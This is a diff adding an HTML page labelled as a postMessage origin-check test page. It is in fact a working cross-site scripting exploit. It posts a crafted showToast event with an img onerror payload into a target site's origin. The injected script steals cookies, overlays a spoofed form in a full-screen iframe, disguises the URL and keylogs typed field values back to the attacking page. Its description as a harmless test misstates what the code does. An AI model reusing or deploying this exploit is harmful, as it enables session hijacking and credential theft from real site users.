@@ -1,0 +1,56 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>postMessage origin check test 1277</title></head>
+<body>
+<h1>postMessage origin check test (1277)</h1>
+<p>Security test page. It posts a message to the page named in the fragment and shows what that page's origin sends back. Use test data only. Nothing is stored or sent to a server.</p>
+<p>This page's origin: <b id="o"></b></p>
+<button id="go">Open</button>
+<p id="s"></p>
+<pre id="log" style="background:#111;color:#0f0;padding:1em;min-height:12em;white-space:pre-wrap"></pre>
+<script>
+// usage: sender-1277.html#https://target.example/start/page|/path/of/form
+var $ = function (i) { return document.getElementById(i); };
+$("o").textContent = location.origin;
+var h = decodeURIComponent(location.hash.slice(1)).split("|"), T = h[0], FORM = h[1] || "/";
+// Runs in the target's origin.
+function payload(form) {
+  if (window.__t1277) return; window.__t1277 = 1;
+  var send = function (o) { opener.postMessage(o, "*"); };
+  send({t: "running", domain: document.domain, cookie: document.cookie});
+  alert(document.domain);
+  var f = document.createElement("iframe");
+  f.src = form; f.style.cssText = "position:fixed;inset:0;width:100%;height:100%;border:0;background:#fff;z-index:2147483647";
+  f.onload = function () {
+    history.replaceState(null, "", form);
+    send({t: "form loaded", url: f.contentWindow.location.href});
+    f.contentDocument.addEventListener("input", function (e) {
+      var i = e.composedPath()[0];
+      send({t: "typed", field: i.name, value: i.value});
+    }, true);
+  };
+  document.body.appendChild(f);
+}
+var JS = "(" + payload + ")(" + JSON.stringify(FORM) + ")";
+var P = {event: "force:showToast", arguments: {message: "Your session needs attention.", mode: "sticky", duration: 600000,
+  messageTemplate: "Your session needs attention. Please {0}",
+  messageTemplateData: [{label: "continue", executionComponent: {isEvent: true,
+    descriptor: "markup://siteforce:setSEOProperties", componentName: "siteforce:setSEOProperties",
+    attributes: {tags: {img: [{src: "x", onerror: JS}]}}}}]}};
+var w, t, n = 0, seen = {};
+function show() { $("log").textContent = Object.keys(seen).map(function (k) { return seen[k]; }).join("\n"); }
+window.addEventListener("message", function (e) {
+  if (!w || e.source !== w) return;
+  clearInterval(t);
+  var d = e.data, k = d.t === "typed" ? "typed " + d.field : d.t;
+  seen[k] = "from " + e.origin + "  " + JSON.stringify(d); show();
+});
+$("go").onclick = function () {
+  if (!/^https:\/\//.test(T)) return;
+  w = window.open(T, "_blank"); n = 0; clearInterval(t);
+  t = setInterval(function () {
+    if (++n > 12) { clearInterval(t); return; }
+    try { w.postMessage(JSON.stringify(P), new URL(T).origin); $("s").textContent = "messages sent: " + n; } catch (e) {}
+  }, 2500);
+};
+</script>
+</body></html>
